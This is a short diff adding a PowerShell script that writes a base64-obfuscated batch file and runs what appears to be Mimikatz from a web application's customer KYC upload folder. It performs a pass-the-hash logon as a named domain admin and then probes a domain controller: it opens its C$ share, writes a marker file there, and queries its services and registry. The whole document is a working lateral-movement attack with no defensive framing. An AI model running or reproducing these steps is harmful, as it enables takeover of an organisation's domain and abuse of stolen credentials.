@@ -1,0 +1,5 @@
+$ErrorActionPreference='Continue'
+[IO.File]::WriteAllBytes('C:\Temp\pth.bat',[Convert]::FromBase64String('QGVjaG8gb2ZmCigKZWNobyA9PT0gd2hvYW1pID09PQp3aG9hbWkKZWNobyA9PT0gb3BlbiBDJCA9PT0KZGlyIFxcZGMwMVxDJCB8IGZpbmRzdHIgL2kgIldpbmRvd3MgVXNlcnMgUHJvZ3JhbSIKZWNobyA9PT0gd3JpdGUgbWFya2VyIHRvIGRjMDEgQyQgPT09CmVjaG8gREEtUFRILU9LICVEQVRFJSAlVElNRSUgPiBcXGRjMDFcQyRcV2luZG93c1xUZW1wXGFydGV4X2RhX21hcmtlci50eHQKZWNobyB3cml0ZV9yYz0lZXJyb3JsZXZlbCUKdHlwZSBcXGRjMDFcQyRcV2luZG93c1xUZW1wXGFydGV4X2RhX21hcmtlci50eHQKZWNobyA9PT0gU0NNIHF1ZXJ5IG9uIGRjMDEgPT09CnNjIFxcZGMwMSBxdWVyeSB0eXBlPSBzZXJ2aWNlIHN0YXRlPSBhY3RpdmUgfCBmaW5kc3RyIC9pICJTRVJWSUNFX05BTUUiCmVjaG8gPT09IHJlYWQgREMgcmVnaXN0cnkgPT09CnJlZyBxdWVyeSBcXGRjMDFcSEtMTVxTWVNURU1cQ3VycmVudENvbnRyb2xTZXRcQ29udHJvbFxDb21wdXRlck5hbWVcQ29tcHV0ZXJOYW1lIC92IENvbXB1dGVyTmFtZQopID4gQzpcVGVtcFxwdGhfb3V0LnR4dCAyPiYxCg=='))
+Start-Process -FilePath 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\mk.exe' -ArgumentList '"privilege::debug"','"sekurlsa::pth /user:adm.r.cruz /domain:corp.mizanchain.com /ntlm:<adm.r.cruz NTLM hash> /run:C:\Temp\pth.bat"'
+Start-Sleep 25
+Get-Content C:\Temp\pth_out.txt
